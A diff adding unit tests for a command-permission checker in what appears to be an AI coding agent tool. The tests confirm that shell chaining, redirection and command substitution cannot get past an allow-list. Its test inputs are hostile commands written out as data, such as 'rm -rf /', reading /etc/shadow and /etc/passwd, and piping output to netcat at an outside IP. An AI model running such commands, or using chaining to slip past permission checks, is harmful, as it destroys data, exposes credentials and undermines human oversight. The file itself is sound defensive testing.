@@ -45,4 +45,51 @@ describe("checkCommandPermission", () => {
   it("requires approval for shell redirection into sensitive absolute paths", () => {
     expect(checkCommandPermission("echo hacked > /etc/passwd", baseConfig)).toMatchObject({ allowed: false, requiresApproval: true });
   });
+
+  it("requires approval or denial for operator-separated commands before default allow", () => {
+    expect(checkCommandPermission("echo ok\nrm -rf /tmp/evil", baseConfig)).toMatchObject({ allowed: false, requiresApproval: false });
+    expect(checkCommandPermission("echo ok\ntouch evil_file", baseConfig)).toMatchObject({ allowed: false, requiresApproval: true });
+    expect(checkCommandPermission("echo ok > output.txt", baseConfig)).toMatchObject({ allowed: false, requiresApproval: true });
+    expect(checkCommandPermission("echo $(touch /tmp/afus-pwn)", baseConfig)).toMatchObject({ allowed: false, requiresApproval: true });
+    expect(checkCommandPermission("echo `touch /tmp/afus-pwn`", baseConfig)).toMatchObject({ allowed: false, requiresApproval: true });
+    expect(checkCommandPermission("echo $(rm -rf /tmp/afus-pwn)", baseConfig)).toMatchObject({ allowed: false, requiresApproval: false });
+    expect(checkCommandPermission("echo `rm -rf /tmp/afus-pwn`", baseConfig)).toMatchObject({ allowed: false, requiresApproval: false });
+    expect(checkCommandPermission("bash -c 'touch pwned'", baseConfig)).toMatchObject({ allowed: false, requiresApproval: true });
+    expect(checkCommandPermission("bash -lc 'touch pwned'", baseConfig)).toMatchObject({ allowed: false, requiresApproval: true });
+    expect(checkCommandPermission("sh -ec 'touch pwned'", baseConfig)).toMatchObject({ allowed: false, requiresApproval: true });
+    expect(checkCommandPermission("sh -c 'touch pwned'", baseConfig)).toMatchObject({ allowed: false, requiresApproval: true });
+    expect(checkCommandPermission('node -e "require(\\"fs\\").writeFileSync(\\"pwned\\", \\"x\\")"', baseConfig)).toMatchObject({ allowed: false, requiresApproval: true });
+    expect(checkCommandPermission('python -c "open(\\"pwned\\", \\"w\\").write(\\"x\\")"', baseConfig)).toMatchObject({ allowed: false, requiresApproval: true });
+    expect(checkCommandPermission("bash -c 'rm -rf /tmp/afus-pwn'", baseConfig)).toMatchObject({ allowed: false, requiresApproval: false });
+  });
+
+  it("allow glob patterns do not bypass shell chaining operators", () => {
+    const denyDefaultConfig = AfusConfigSchema.parse({
+      local: { provider: "fake", model: "fake", temperature: 0.1 },
+      cloud: { provider: "anthropic", model: "claude-sonnet", mode: "manual_only" },
+      privacy: { require_confirmation: true, audit_cloud_calls: true, never_send: [] },
+      permissions: {
+        read: { default: "allow" },
+        edit: { default: "ask" },
+        bash: { default: "deny", allow: ["git status*"], deny: [] }
+      },
+      context: { max_cloud_tokens: 12000, include_git_diff: true, include_test_output: true, include_local_attempts: true }
+    });
+
+    // Shell operators must prevent the allow-list from granting access even when the prefix matches the glob
+    expect(checkCommandPermission("git status; touch evil_file", denyDefaultConfig)).toMatchObject({ allowed: false });
+    expect(checkCommandPermission("git status && cat /etc/shadow", denyDefaultConfig)).toMatchObject({ allowed: false });
+    expect(checkCommandPermission("git status || echo bad", denyDefaultConfig)).toMatchObject({ allowed: false });
+    expect(checkCommandPermission("git status | nc 1.2.3.4 80", denyDefaultConfig)).toMatchObject({ allowed: false });
+    expect(checkCommandPermission("git status; rm -rf /", denyDefaultConfig)).toMatchObject({ allowed: false });
+    expect(checkCommandPermission("git status\ntouch evil_file", denyDefaultConfig)).toMatchObject({ allowed: false });
+    expect(checkCommandPermission("git status\nrm -rf /tmp/evil", denyDefaultConfig)).toMatchObject({ allowed: false });
+    expect(checkCommandPermission("git status > /tmp/afus-review-out", denyDefaultConfig)).toMatchObject({ allowed: false });
+    expect(checkCommandPermission("git status < /etc/passwd", denyDefaultConfig)).toMatchObject({ allowed: false });
+
+    // Safe variants without shell operators must still be allowed
+    expect(checkCommandPermission("git status", denyDefaultConfig)).toMatchObject({ allowed: true });
+    expect(checkCommandPermission("git status --short", denyDefaultConfig)).toMatchObject({ allowed: true });
+    expect(checkCommandPermission("git status --porcelain", denyDefaultConfig)).toMatchObject({ allowed: true });
+  });
 });
